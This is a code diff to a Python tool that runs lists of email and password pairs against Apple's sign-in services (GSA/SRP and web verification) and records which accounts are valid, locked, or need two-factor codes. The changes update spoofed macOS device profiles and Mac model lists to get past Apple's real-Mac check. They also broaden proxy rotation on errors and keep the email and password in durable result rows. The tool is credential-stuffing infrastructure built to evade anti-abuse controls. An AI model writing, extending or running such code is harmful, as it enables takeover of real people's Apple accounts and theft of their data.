@@ -37,6 +37,81 @@ from platform_runtime import atomic_json_replace
 
 SHUFFLE_SEED = 20261125
 DELAYED_RETRY_SECONDS = 3.0
+STREAM_READ_AHEAD_RECORDS = 10_000
+SEGMENT_SAMPLE_CAP = 4096  # 每进程、每指标；长任务保持定长诊断内存
+DEBUG_FLAG = os.path.join(
+    os.path.dirname(os.path.abspath(__file__)), 'data', 'debug.enabled')
+_DEBUG_CACHE = {'path': '', 'checked_at': 0.0, 'enabled': False}
+_DEBUG_CACHE_LOCK = threading.Lock()
+
+# Normal durable rows intentionally contain only the export identity,
+# classification and one short reason. Rich rows remain in the bounded live
+# in-memory dashboard; full durable detail is enabled only during diagnostics.
+COMPACT_RESULT_KEYS = (
+    'source_row_id', 'email', 'password', 'status',
+)
+
+
+def result_debug_enabled(path=None, now=None):
+    """Check the shared on-demand flag at most once per second per process."""
+    target = os.path.realpath(path or DEBUG_FLAG)
+    clock = time.monotonic() if now is None else float(now)
+    with _DEBUG_CACHE_LOCK:
+        cached = _DEBUG_CACHE
+        if cached['path'] == target and clock - cached['checked_at'] < 1.0:
+            return bool(cached['enabled'])
+        enabled = os.path.isfile(target)
+        cached.update(path=target, checked_at=clock, enabled=enabled)
+        return enabled
+
+
+def compact_result_payload(row, debug=False):
+    """Return account/password/status/reason, or full detail for diagnostics."""
+    value = dict(row or {})
+    if debug:
+        return value
+    compact = {key: value[key] for key in COMPACT_RESULT_KEYS
+               if key in value and value[key] is not None}
+    status = str(value.get('status') or value.get('final') or 'unknown')
+    compact.setdefault('status', status)
+    detail = str(value.get('detail') or '')
+    apple_ec = value.get('ec')
+    web_ec = value.get('web_ec')
+    http = value.get('http')
+    if apple_ec is not None:
+        reason = f'apple_ec={apple_ec}'
+    elif web_ec is not None:
+        reason = f'web_ec={web_ec}'
+    elif http is not None and str(http).strip() not in ('', '0', '200'):
+        reason = f'http={http}'
+    elif 'au=secondaryAuth' in detail:
+        reason = 'au=secondaryAuth'
+    elif 'au=repair' in detail:
+        reason = 'au=repair'
+    else:
+        reason = f'status={status}'
+    compact['detail'] = reason
+    return compact
+
+
+def compact_result_event(event, debug=None):
+    """Persist rich rows only when the independent debug mode is enabled."""
+    if event.get('_control'):
+        return event
+    enabled = result_debug_enabled() if debug is None else bool(debug)
+    value = dict(event)
+    live_row = dict(value.get('row') or {})
+    durable = compact_result_payload(live_row, enabled)
+    private = value.get('ledger_row')
+    if isinstance(private, dict) and isinstance(private.get('result'), dict):
+        private = dict(private)
+        private['result'] = compact_result_payload(private['result'], enabled)
+    elif isinstance(private, dict):
+        private = compact_result_payload(private, enabled)
+    value['row'] = live_row
+    value['line'] = json.dumps(durable, ensure_ascii=False, separators=(',', ':'))
+    value['ledger_row'] = private
+    return value
 
 
 class DelayedRetryQueue:
@@ -68,6 +143,7 @@ class DelayedRetryQueue:
         self._producer_done = False
         self._producer_error = None
         self._stopped = False
+        self._paused = False
         self._producer = threading.Thread(
             target=self._produce, args=(iter(rows),),
             name='account-producer', daemon=True)
@@ -114,7 +190,7 @@ class DelayedRetryQueue:
         with self._condition:
             # Keep the worker cohort alive while the bounded producer is
             # waiting for admission space, even if ready is momentarily empty.
-            return self._admitted + (0 if self._producer_done else 1)
+            return self._admitted + (0 if self._producer_done or self._paused else 1)
 
     def delayed_count(self):
         with self._condition:
@@ -123,6 +199,8 @@ class DelayedRetryQueue:
     def ready_wait(self):
         """Return 0 for ready work, seconds until retry, or None if empty."""
         with self._condition:
+            if self._paused:
+                return 0.05 if self._inflight else None
             if self._delayed and self._delayed[0][0] <= self._clock():
                 return 0.0
             if self._normal:
@@ -135,6 +213,8 @@ class DelayedRetryQueue:
 
     def take(self):
         with self._condition:
+            if self._paused:
+                return None, None, False
             if not self._normal and not self._delayed and not self._producer_done:
                 self._condition.wait(0.1)
             now = self._clock()
@@ -158,6 +238,14 @@ class DelayedRetryQueue:
                 raise RuntimeError('cannot defer a task that is not inflight')
             size = self._inflight.pop(ticket)
             self._thread_ticket.value = None
+            if self._paused:
+                # A paused retry is intentionally left non-terminal.  Resume
+                # rereads it from the durable byte ledger instead of keeping
+                # this process alive for another network attempt.
+                self._admitted -= 1
+                self._admitted_bytes -= size
+                self._condition.notify_all()
+                return 0
             self._sequence += 1
             heapq.heappush(
                 self._delayed,
@@ -203,7 +291,8 @@ class DelayedRetryQueue:
 
     def finished(self):
         with self._condition:
-            return (self._producer_done and self._producer_error is None
+            return ((self._paused or self._producer_done)
+                    and self._producer_error is None
                     and self._admitted == 0)
 
     def producer_error(self):
@@ -220,8 +309,31 @@ class DelayedRetryQueue:
                 'producer_done': self._producer_done,
                 'producer_error': (type(self._producer_error).__name__
                                    if self._producer_error else ''),
-                'stopped': self._stopped,
+                'stopped': self._stopped, 'paused': self._paused,
             }
+
+    def request_pause(self):
+        """Stop admission, drop queued work, and let inflight work finish.
+
+        Dropped records have no terminal ledger row, so the existing resume
+        path reads them again.  Only records already owned by workers remain.
+        """
+        with self._condition:
+            if self._paused:
+                return self._admitted
+            self._paused = True
+            self._stopped = True
+            queued = list(self._normal)
+            delayed = list(self._delayed)
+            self._normal.clear()
+            self._delayed.clear()
+            released = len(queued) + len(delayed)
+            released_bytes = sum(item[2] for item in queued)
+            released_bytes += sum(item[5] for item in delayed)
+            self._admitted -= released
+            self._admitted_bytes -= released_bytes
+            self._condition.notify_all()
+            return self._admitted
 
     def stop(self):
         with self._condition:
@@ -473,6 +585,9 @@ def open_byte_account_rows(path, plan_path, shard_id, out_path, task_id='',
         out_path + '.byte-ledger.sqlite3', jsonl_path=out_path,
         manifest=manifest)
     checkpoint = ledger.checkpoint()
+    has_existing_terminals = bool(
+        int(checkpoint.get('durable_valid_terminal') or 0)
+        or int(checkpoint.get('durable_skipped_terminal') or 0))
     state = {
         'discovered_valid': int(checkpoint['retired_prefix_valid']),
         'discovered_physical': int(checkpoint['retired_prefix_physical']),
@@ -493,7 +608,8 @@ def open_byte_account_rows(path, plan_path, shard_id, out_path, task_id='',
         selected = int(checkpoint['retired_prefix_valid'])
         try:
             for line in source.iter_lines():
-                existing = ledger.has_terminal(line.line_start_offset)
+                existing = (has_existing_terminals and
+                            ledger.has_terminal(line.line_start_offset))
                 if line.kind is LineKind.VALID:
                     selected += 1
                     state['discovered_valid'] = selected
@@ -572,14 +688,32 @@ def classify_web_method(web, trace=None):
     return 'repair_unspecified'
 
 
-def refine_repair_web_status(gsa_status, web, trace=None):
-    """仅在 Web 完成 SRP 后明确证明密码时改归“密码正确”。"""
+def needs_secondary_web_verification(status, auth_type, verify_repair=False,
+                                     web_resume=False, *, spd_decided=False, debug_verify=False):
+    """Default to GSA/SPD; checkbox enables secondaryAuth/repair Web review."""
+    auth = str(auth_type or '').strip().casefold()
+    return bool(web_resume or (debug_verify and status in ('valid', 'need_2fa')) or (
+        bool(verify_repair) and status in ('valid', 'need_2fa')
+        and auth in ('secondaryauth', 'repair')))
+
+
+def refine_repair_web_status(gsa_status, web, trace=None, *,
+                             required=False, web_status=None):
+    """Web明确证明密码才算正确；强制核验时采用Web的明确结论。"""
     web = web if isinstance(web, dict) else {}
     auth = web_auth_type(web, trace)
     status = str(web.get('status') or '').strip().casefold()
     if auth in ('sa', 'non-sa') and status in ('valid', 'needs_setup'):
         return 'valid'
-    return gsa_status
+    if not required:
+        return gsa_status
+    verdict = str(web_status or status or 'error').strip().casefold()
+    if verdict in ('wrong_password', 'security_lock', 'locked',
+                   'not_active', 'not_found', 'need_2fa'):
+        return verdict
+    if verdict in ('web_timeout', 'web_unavailable', 'timeout'):
+        return 'timeout'
+    return 'error'
 
 
 # 只有这些原因值得换环境重试；明确结论（密码错/锁定/不存在/双重验证）绝不重试
@@ -593,21 +727,12 @@ RETRY_NONE = None
 # Apple 对部分账号要求"必须用真 Mac 登录"，GSA 通道满足不了，不重试也不改判
 EC_NEED_MAC = -23782
 
-# anisette 服务（sidestore 等）注册时写死 macOS 10.12.6，低于 Apple 门槛 10.13，
-# 对高风险账号直接回 -23782。正确做法是**注册时就把型号报给它**（同 cluster-lab），
-# 不是事后改回包头：型号、系统、UA 三者要自洽，且同一台设备必须永远一致。
-# 这里用 10.13.6 + 2013-2016 老机型——刚好过线，且这套组合本来就能跑该版本。
-_OS = 'Mac OS X;10.13.6;17G65'
-_UA = 'akd/1.0 CFNetwork/902.2 Darwin/17.7.0'
+# macOS Sonoma candidate profile. Only newly allocated identities use this profile.
+# Keep version/build/UA/model together; never rewrite a provisioned old identity.
+_OS = 'Mac OS X;14.4.1;23E224'
+_UA = 'akd/1.0 CFNetwork/1494.0.7 Darwin/23.4.0'
 _KIT = '<com.apple.AuthKit/1 (com.apple.akd/1.0)>'
-DEVICE_MODELS = (
-    'MacBookPro11,1', 'MacBookPro11,2', 'MacBookPro11,3', 'MacBookPro11,4', 'MacBookPro11,5',
-    'MacBookPro12,1', 'MacBookPro13,1', 'MacBookPro13,2', 'MacBookPro13,3',
-    'MacBookPro14,1', 'MacBookPro14,2', 'MacBookPro14,3',
-    'MacBookAir6,1', 'MacBookAir6,2', 'MacBookAir7,1', 'MacBookAir7,2',
-    'iMac14,1', 'iMac14,2', 'iMac14,3', 'iMac14,4', 'iMac15,1', 'iMac16,1', 'iMac16,2', 'iMac17,1',
-    'Macmini7,1', 'MacPro6,1',
-)
+DEVICE_MODELS = ('MacBookPro15,1', 'MacBookPro16,1', 'Macmini9,1')
 
 
 def device_profile(pool, slot):
@@ -769,8 +894,8 @@ def classify_web(web, trace=None):
 
 
 def web_retryable(status):
-    """只有 Web 补充请求的真实链路故障才需要换出口。"""
-    return status in ('web_timeout', 'web_unavailable')
+    """Web 链路故障或无法细分的 error 都换出口重试。"""
+    return status in ('web_timeout', 'web_unavailable', 'error')
 
 
 def retry_attempt_state(context):
@@ -808,8 +933,9 @@ def merge_result_events(results, events):
         results.setdefault('by_raw', {})
         results['by_raw'][raw_status] = results['by_raw'].get(raw_status, 0) + 1
         seg = results.setdefault('seg', {
-            'ip': [], 'otp': [], 'chk': [], 'gap': [], 'loop': [],
-            'chk_cpu': [], 'bucket_cpu': [], 'otp_cpu': [], 'tail_cpu': [],
+            name: collections.deque(maxlen=SEGMENT_SAMPLE_CAP)
+            for name in ('ip', 'otp', 'chk', 'gap', 'loop',
+                         'chk_cpu', 'bucket_cpu', 'otp_cpu', 'tail_cpu')
         })
         seg['chk_cpu'].append(event['chk_cpu'])
         seg['bucket_cpu'].append(event['bucket_cpu'])
@@ -954,12 +1080,14 @@ def main():
                     help='固定字节分片计划；启用后不上传、不计数、不建立账号索引')
     ap.add_argument('--byte-shard', type=int, default=-1, dest='byte_shard')
     ap.add_argument('--byte-task-id', default='', dest='byte_task_id')
+    ap.add_argument('--pause-file', default='', dest='pause_file',
+                    help='存在时停止领取新账号，已领取线程完成后安全退出')
     ap.add_argument('--max-line-bytes', type=int, default=64 * 1024,
                     dest='max_line_bytes')
     ap.add_argument('--api', default=proxy_api_default())
     ap.add_argument('--fastcheck', default='',
                     help='fastcheck 所在目录；留空则用包内自带的 fastcheck/')
-    ap.add_argument('--device-root', default='./data/devices-simple')
+    ap.add_argument('--device-root', default='./data/devices-macos14-4-1-macosx')
     ap.add_argument('--device-slots', default=None,
                     help='本进程独占槽位，逗号分隔；未传=加载全部，- = 空分组')
     ap.add_argument('--new-slot-start', type=int, default=0, dest='new_slot_start',
@@ -1189,7 +1317,7 @@ def main():
     # 设备与公共头准备好之前不分配账号。共享队列仅在真正准备发业务
     # 请求时弹出一条，因此注册等待/失败不会污染任何账号结果。
     task_queue = DelayedRetryQueue(
-        iter(rows), ready_max=8192, max_records=16384,
+        iter(rows), ready_max=STREAM_READ_AHEAD_RECORDS, max_records=16384,
         max_bytes=64 * 1024 * 1024)
     active_workers = min(remaining_count, max(1, args.threads))
     missing_devices = max(0, active_workers - loaded_devices)
@@ -1235,6 +1363,7 @@ def main():
                'public_header_ready': 0, 'public_header_retries': 0}
     results['checkpoint'] = checkpoint
     stop = threading.Event()
+    pause_requested = threading.Event()
     first_result = threading.Event()
     first_public_header = threading.Event()
     device_pool_cv = threading.Condition()
@@ -1245,6 +1374,20 @@ def main():
         'accounts_claimed': 0, 'public_header_waiting': 0,
         'public_header_ready': 0, 'public_header_retries': 0,
     }
+
+    def watch_pause_request():
+        while not stop.is_set() and not pause_requested.is_set():
+            if args.pause_file and os.path.isfile(args.pause_file):
+                pause_requested.set()
+                task_queue.request_pause()
+                with device_pool_cv:
+                    device_pool_cv.notify_all()
+                return
+            stop.wait(0.1)
+
+    pause_thread = threading.Thread(
+        target=watch_pause_request, name='pause-watch', daemon=True)
+    pause_thread.start()
 
     # 每个工作线程只写自己的两个定长槽位；live_writer 只读快照，避免为了
     # 埋点再引入一个全局锁。current 能回答“现在卡在哪”，wall_seconds 能
@@ -1359,6 +1502,7 @@ def main():
             stats_runtime['cpu'] = round(time.thread_time() - cpu0, 3)
 
     def publish_result_event(event):
+        event = compact_result_event(event)
         event['_scheduler_ticket'] = task_queue.terminal_ticket()
         while True:
             if result_failure:
@@ -2179,13 +2323,17 @@ def main():
                 web_ms = float(context.get('web_ms') or 0.0)
                 final_status = status
                 overridden = False
-                # 只对 au=repair 复核：GSA 的 au 是个大伞，只说"要继续验证"，
-                # 具体是验证码还是安全修复不明确，才值得用 web 细化一次。
-                # au=hsa/hsa2 本身就是明确的验证码流程，不做复核。
+                # 默认采用 GSA/SPD；勾选 Web 后复核 secondaryAuth/repair。
+                # 保留原始 GSA 证据，执行 Web 后最终采用 Web 结论。
                 auth_type = str(result.get('auth_type') or '').strip().casefold()
-                wants_web = (web_resume or
-                             (bool(args.verify_web) and status == 'need_2fa'
-                              and auth_type == 'repair'))
+                debug_web_reference = (
+                    os.environ.get('GSA_SPD_DEBUG_VERIFY') == '1'
+                    and result.get('password_verified') is True
+                    and status in ('valid', 'need_2fa'))
+                wants_web = needs_secondary_web_verification(
+                    status, auth_type, bool(args.verify_web), web_resume,
+                    spd_decided=(result.get('gsa_spd_decided') is True),
+                    debug_verify=debug_web_reference)
                 if wants_web:
                     from fastcheck.protocols import idmsa
                     wt0, wc0 = time.perf_counter(), time.thread_time()
@@ -2257,10 +2405,12 @@ def main():
                             deferred_retry = True
                         else:
                             web_rotation_exhausted = True
-                    # sa/non-sa 表示 Web 已完成 SRP 密码验证；与
-                    # cluster-lab 一致归入“密码正确”。其他 Web
-                    # 结果只做细分，不覆盖 GSA 结论。
-                    final_status = refine_repair_web_status(status, web, web_trace)
+                    # Web 已执行则以其结论为最终结果（sa/non-sa 为密码正确）。
+                    # Web 链路失败仍保留 timeout/error，不冒充账号业务状态。
+                    final_status = refine_repair_web_status(
+                        status, web, web_trace,
+                        required=True,
+                        web_status=web_status)
                     overridden = final_status != status
                 if deferred_retry:
                     break
@@ -2294,6 +2444,12 @@ def main():
                        'final': final_status,
                        'overridden': overridden,
                        'ec': result.get('apple_ec'),
+                       'spd_bytes': result.get('spd_bytes'),
+                       'spd_capture': result.get('spd_capture'),
+                       'spd_facts': result.get('spd_facts'),
+                       'spd_rule': result.get('spd_rule'),
+                       'account_two_factor_status': result.get('account_two_factor_status'),
+                       'gsa_auth_type': result.get('auth_type'),
                        'detail': str(result.get('apple_message')
                                      or result.get('detail') or '')[:160],
                        'http': result.get('http'), 'ms': round(elapsed, 1),
@@ -2309,6 +2465,7 @@ def main():
                        'web_status': web_status, 'web_ec': web_ec,
                        'web_detail': web_detail, 'web_method': web_method,
                        'web_auth_type': web_auth,
+                       'debug_web_reference': debug_web_reference,
                        'web_attempts': web_attempts,
                        'web_proxy_rotations': web_proxy_rotations,
                        'web_rotation_exhausted': web_rotation_exhausted,
@@ -2510,11 +2667,15 @@ def main():
             final = json.load(handle)
         # 状态必须由"实际完成数 vs 预期数"决定，不能无条件标完成
         final['finished'] = complete_now
-        final['status'] = 'complete' if complete_now else 'incomplete'
+        final['status'] = ('complete' if complete_now else
+                           'paused' if pause_requested.is_set() else 'incomplete')
         final['stop_reason'] = ('completed' if complete_now else
+                                'paused' if pause_requested.is_set() else
                                 'caught_error' if caught_error is not None else
                                 'worker_incomplete')
         final['stop_message'] = ('任务正常完成' if complete_now else
+                                 '任务已暂停；已领取线程已完成，可继续运行'
+                                 if pause_requested.is_set() else
                                  f'捕获到错误：{stop_error}'
                                  if caught_error is not None else
                                  '工作进程提前退出，数据未全部处理')
@@ -2539,8 +2700,11 @@ def main():
             'size': result_events.qsize(), 'max': result_queue_max,
         }
         final['startup'] = dict(final.get('startup') or {},
-                                phase='complete' if complete_now else 'stopped',
-                                message='任务已完成' if complete_now else '任务未完整完成',
+                                phase=('complete' if complete_now else
+                                       'paused' if pause_requested.is_set() else 'stopped'),
+                                message=('任务已完成' if complete_now else
+                                         '任务已安全暂停，可继续运行'
+                                         if pause_requested.is_set() else '任务未完整完成'),
                                 elapsed=round(wall, 1))
         atomic_json_replace(args.live, final)
     except OSError:
